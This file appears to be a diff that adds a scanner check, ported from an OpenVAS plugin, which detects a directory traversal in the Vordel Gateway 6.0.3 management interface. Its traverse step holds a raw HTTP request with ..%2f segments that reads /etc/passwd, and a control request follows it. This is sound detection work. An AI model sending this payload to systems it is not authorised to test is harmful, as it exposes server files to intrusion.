@@ -1,0 +1,95 @@
+# Vordel Gateway <= 6.0.3 directory traversal (no CVE)
+#
+# The management interface of Vordel Gateway 6.0.3 decodes %2f after resolving the path, so a request under /manager/
+# made of ..%2f segments returns any file readable by the server account.
+#
+# Detection (QoD 75, read-only): a verbatim HTTP/1.0 request for /manager/ + ..%2f x9 + etc%2fpasswd is sent with
+# tcp_connect, because an HTTP client normalises the path. The reply must be a 200 that carries the passwd signature
+# (root:x:0:0). Control: the same request for a random absent file name must not carry a signature, so blanket
+# responders and honeypots are not reported (fail-closed). It also runs on TCP port 8090, the default of the
+# management interface.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_vordel_gateway_47975.nasl (GPL-2.0-only)
+# (the NVT body is the source of this check); improvement: absent-file control.
+uid: b31b757b-3cac-4aa6-88dc-4d12c82a68fb
+name: "Vordel Gateway manager directory traversal"
+description: |
+  The management interface of Vordel Gateway 6.0.3 and earlier decodes %2f after resolving the request path, which
+  lets an attacker read any file the server account can read.
+
+  This check sends a raw HTTP/1.0 request for /manager/ followed by nine ..%2f segments and etc%2fpasswd, and reports
+  the server when the 200 reply carries the content of /etc/passwd. A request for a random absent file name must not
+  return a passwd signature. The requests only read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [vordel, directory-traversal, gateway]
+services: [http, https]
+ports: [8090]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/"
+  # OpenVAS/Greenbone NASL 2011/gb_vordel_gateway_47975.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-tr
+    action: set_var
+    var_name: tr
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: traverse
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /manager/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: tr
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(tr.banner) == "string" { tr.banner } else { "" };
+      #{ ok: tr.connected && ereg("^HTTP/1[.][01] 200", b) && ereg("root:.*:0:0", b) }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET /manager/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2f{{g.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && b != "" && !ereg("root:.*:0:0", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Vordel Gateway manager directory traversal"
+        description: "A request under /manager/ made of ..%2f segments returned the content of /etc/passwd, while the same request for a random file name did not."
+        remediation: "Upgrade Vordel Gateway to a release that fixes the path handling, or restrict access to the management interface."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /manager/..%2f(x9)etc%2fpasswd on port {{port}} returned a passwd file; a random file name did not"
+      stop: true
